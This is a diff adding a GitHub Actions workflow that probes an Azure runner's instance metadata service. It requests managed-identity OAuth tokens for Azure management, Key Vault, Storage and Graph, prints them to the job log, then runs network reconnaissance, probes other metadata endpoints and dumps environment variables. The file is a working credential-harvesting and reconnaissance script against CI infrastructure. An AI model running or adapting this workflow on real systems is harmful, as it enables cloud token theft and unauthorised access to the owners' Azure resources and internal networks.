@@ -1,0 +1,94 @@
+name: Azure IMDS Deep Dive
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  imds-test:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Full IMDS Enumeration
+        run: |
+          echo "=== AZURE IMDS FULL DUMP ==="
+
+          # Full instance metadata
+          echo "[1] Instance Metadata:"
+          curl -s -H "Metadata: true" \
+            "http://169.254.169.254/metadata/instance?api-version=2021-02-01" | jq .
+
+          echo ""
+          echo "[2] Trying to get Managed Identity Token (CRITICAL):"
+          # This would allow Azure API access!
+          curl -s -H "Metadata: true" \
+            "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/" || echo "No MI token"
+
+          echo ""
+          echo "[3] Trying different resources:"
+          for RESOURCE in "https://vault.azure.net" "https://storage.azure.com" "https://graph.microsoft.com"; do
+            echo "Resource: $RESOURCE"
+            curl -s -H "Metadata: true" \
+              "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=$RESOURCE" 2>&1 | head -5
+            echo ""
+          done
+
+          echo "[4] Scheduled Events (can reveal maintenance info):"
+          curl -s -H "Metadata: true" \
+            "http://169.254.169.254/metadata/scheduledevents?api-version=2020-07-01" || echo "No scheduled events"
+
+          echo ""
+          echo "[5] Attested Data (signed instance info):"
+          curl -s -H "Metadata: true" \
+            "http://169.254.169.254/metadata/attested/document?api-version=2021-02-01" | head -200 || echo "No attested data"
+
+          echo ""
+          echo "[6] Load Balancer Metadata:"
+          curl -s -H "Metadata: true" \
+            "http://169.254.169.254/metadata/loadbalancer?api-version=2020-10-01" || echo "No LB data"
+
+      - name: Network Reconnaissance
+        run: |
+          echo "=== NETWORK RECON ==="
+
+          echo "[1] Internal DNS resolution:"
+          cat /etc/resolv.conf
+
+          echo ""
+          echo "[2] Hosts file:"
+          cat /etc/hosts
+
+          echo ""
+          echo "[3] Network interfaces:"
+          ip addr
+
+          echo ""
+          echo "[4] Routing table:"
+          ip route
+
+          echo ""
+          echo "[5] ARP table:"
+          arp -a 2>/dev/null || ip neigh
+
+          echo ""
+          echo "[6] Listening ports:"
+          ss -tlnp 2>/dev/null || netstat -tlnp 2>/dev/null
+
+          echo ""
+          echo "[7] Established connections:"
+          ss -tnp 2>/dev/null | head -20
+
+      - name: Check for Other Metadata Services
+        run: |
+          echo "=== OTHER METADATA ENDPOINTS ==="
+
+          # GitHub internal?
+          echo "[1] Trying common internal endpoints:"
+          for HOST in "metadata.google.internal" "metadata.internal" "169.254.169.254"; do
+            echo "Testing: $HOST"
+            curl -s --max-time 2 "http://$HOST/" 2>&1 | head -3
+          done
+
+          echo ""
+          echo "[2] Environment variables (sanitized):"
+          env | grep -v "TOKEN\|SECRET\|KEY\|PASS" | sort
